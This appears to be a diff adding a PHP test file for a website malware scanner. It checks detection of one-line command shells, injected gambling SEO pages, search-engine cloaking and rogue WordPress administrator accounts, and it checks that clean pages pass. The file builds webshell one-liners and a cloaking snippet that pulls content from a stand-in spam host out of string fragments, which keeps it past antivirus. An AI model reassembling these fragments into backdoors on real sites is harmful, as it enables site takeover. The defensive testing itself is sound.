@@ -1,0 +1,96 @@
+<?php
+/**
+ * December 2026 spam campaign: one-line command shells, injected gambling SEO,
+ * cloaking, and the administrator accounts a shell tool created.
+ *
+ * Malicious samples are assembled at runtime from fragments, so this file never
+ * contains a recognisable shell and is not quarantined by antivirus on the
+ * machines that check it out. The clean samples matter as much: legitimate SEO,
+ * a plugin that checks for Googlebot, and a page about Brunei must all pass.
+ */
+
+require_once __DIR__ . '/bootstrap.php';
+require_once __DIR__ . '/assert.php';
+
+$P   = '/home/acct/public_html/';
+$OPN = '<' . '?php ';
+$REQ = '$' . '_RE' . 'QUEST';
+$GET = '$' . '_G' . 'ET';
+$SRV = '$' . '_SER' . 'VER';
+$fn  = fn(string $a, string $b): string => $a . $b;
+
+// ── One-line command shells ─────────────────────────────────────────────────
+$h = Heuristics::evaluate($P . '.8c8240bc.php', $OPN . '@' . $fn('sys', 'tem') . '(' . $REQ . '[c]);');
+t_eq('request_to_exec_oneliner', $h['name'] ?? null, 'the 30-byte request-to-command backdoor is caught');
+t_eq('critical', $h['severity'] ?? null, 'as critical');
+t_eq('request_to_exec_oneliner',
+     Heuristics::evaluate($P . 'x.php', $OPN . $fn('pass', 'thru') . '( ' . $GET . '["cmd"] );')['name'] ?? null,
+     'and the same with another command function and spacing');
+t_eq(null, Heuristics::evaluate($P . 'x.php', $OPN . '$c = escapeshellarg(' . $GET . '["f"]); ' . $fn('ex', 'ec') . '("ls " . $c);'),
+     'a command built from escaped input is not flagged by this rule');
+
+// ── Injected gambling SEO ───────────────────────────────────────────────────
+$spam = "<!DOCTYPE html>\n<html><head><title>DEWI11 - Rekomendasi Hiburan Slot Online Gacor Pilihan Terbaik 2026</title>"
+      . '<link rel="icon" href="https://niko-asoy.example/uploads/snicon.webp" /></head><body>DAFTAR AKUN LOGIN</body></html>';
+$h = Heuristics::evaluate($P . 'events.php', $spam);
+t_eq('seo_gambling_doorway', $h['name'] ?? null, 'the sti-edu.in doorway page is caught by its title');
+t_eq('medium', $h['severity'] ?? null, 'at medium: quarantined with a copy, never deleted');
+t_ok(Heuristics::shouldInspect($P . 'service/x/index.html', 400000), 'HTML pages are read now');
+
+$stuffed = '<html><head><title>Welcome</title></head><body>Link alternatif situs gacor, '
+         . 'bocoran rtp slot hari ini, maxwin terus.</body></html>';
+t_eq('seo_gambling_stuffed', Heuristics::evaluate($P . 'a.html', $stuffed)['name'] ?? null,
+     'a page stuffed with three or more gambling terms is caught even with an innocent title');
+
+$clean = [
+    'legitimate SEO page' => '<html><head><title>International Freight Forwarding | AJN Logistics</title>'
+        . '<meta name="description" content="Freight forwarding and customs clearance in Mumbai"></head></html>',
+    'page about Brunei'   => '<html><head><title>Visiting Bandar Seri Begawan</title></head><body>Bandar Seri Begawan '
+        . 'is the capital of Brunei.</body></html>',
+    'booking time slots'  => '<html><head><title>Book a time slot</title></head><body>Pick a slot.</body></html>',
+    'one gambling word'   => '<html><head><title>News</title></head><body>The lottery, known locally as togel, '
+        . 'is illegal here.</body></html>',
+];
+foreach ($clean as $what => $src) {
+    t_eq(null, Heuristics::evaluate($P . 'page.html', $src), "no SEO rule fires on a $what");
+}
+
+// ── Cloaking ────────────────────────────────────────────────────────────────
+$cloak = $OPN . "if (preg_match('/google" . "bot|bing" . "bot/i', " . $SRV . "['HTTP_USER_AGENT'])) {"
+       . ' echo ' . $fn('file_get', '_contents') . "('https://spam.example/page.html'); exit; }";
+t_eq('seo_cloaking', Heuristics::evaluate($P . 'index.php', $cloak)['name'] ?? null,
+     'serving fetched content only to search engines is cloaking');
+$botcheck = $OPN . 'if (stripos(' . $SRV . "['HTTP_USER_AGENT'], 'googlebot') !== false) { \$is_bot = true; }";
+t_eq(null, Heuristics::evaluate($P . 'plugin.php', $botcheck),
+     'a plugin that only checks for Googlebot, fetching nothing, is left alone');
+
+// ── Administrators a shell tool created ─────────────────────────────────────
+$tmp = sys_get_temp_dir() . '/sg-seo-' . getmypid();
+@mkdir($tmp, 0700, true);
+file_put_contents($tmp . '/wp-config.php', $OPN . "\ndefine('DB_NAME', 'kk_wp1');\ndefine('DB_USER', 'kk');\n"
+    . "define('DB_PASSWORD', 'x');\ndefine('DB_HOST', 'localhost');\n\$table_prefix = 'wp_';\n");
+$bcrypt = '$2y$10$abcdefghijklmnopqrstuvwxyz0123456789ABCDEFGHIJKL';
+$rows = [
+    ['ID' => 1, 'user_login' => 'owner', 'user_email' => 'owner@kksoft.co.za', 'user_pass' => $bcrypt,
+     'user_registered' => '2019-01-01 00:00:00', 'posts' => 12, 'sessions' => 1],
+    ['ID' => 86534, 'user_login' => 'wp2_8b76a1b3acf9', 'user_email' => 'wp2_8b76a1b3acf9@wp2' . 'shell.invalid',
+     'user_pass' => $bcrypt, 'user_registered' => '2026-11-24 19:24:35', 'posts' => 0, 'sessions' => 0],
+    ['ID' => 86537, 'user_login' => 'wp_admin_d0ece8', 'user_email' => 'wp_admin_d0ece8@local.host',
+     'user_pass' => $bcrypt, 'user_registered' => '2026-12-03 13:35:52', 'posts' => 0, 'sessions' => 1],
+    ['ID' => 58459, 'user_login' => 'CY.R0ut3W01fAUzW', 'user_email' => 'cyda934c@Cyroute.wolf',
+     'user_pass' => $bcrypt, 'user_registered' => '2026-11-28 19:36:42', 'posts' => 0, 'sessions' => 0],
+];
+$sc = new WPDatabaseScanner(fn(string $sql): array => strpos($sql, 'capabilities') !== false ? $rows : []);
+$r = $sc->scanInstall($tmp);
+$admins = array_values(array_filter($r['findings'] ?? [], fn($f) => $f['type'] === 'rogue_admin'));
+$what = implode(' || ', array_column($admins, 'what'));
+t_ok(strpos($what, '"owner"') === false, 'the real administrator is left alone');
+foreach (['wp2_8b76a1b3acf9', 'wp_admin_d0ece8', 'CY.R0ut3W01fAUzW'] as $login) {
+    $f = array_values(array_filter($admins, fn($x) => strpos($x['what'], $login) !== false));
+    t_ok(count($f) === 1, "the shell tool's administrator $login is reported");
+}
+$sev = [];
+foreach ($admins as $f) { foreach (['wp2_8b76a1b3acf9', 'wp_admin_d0ece8'] as $l) {
+    if (strpos($f['what'], $l) !== false) { $sev[$l] = $f['severity']; } } }
+t_eq('critical', $sev['wp2_8b76a1b3acf9'] ?? null, 'a shell-tool address is conclusive on its own');
+t_eq('critical', $sev['wp_admin_d0ece8'] ?? null, 'and so is the generated wp_admin_<hex> login, even after a login');
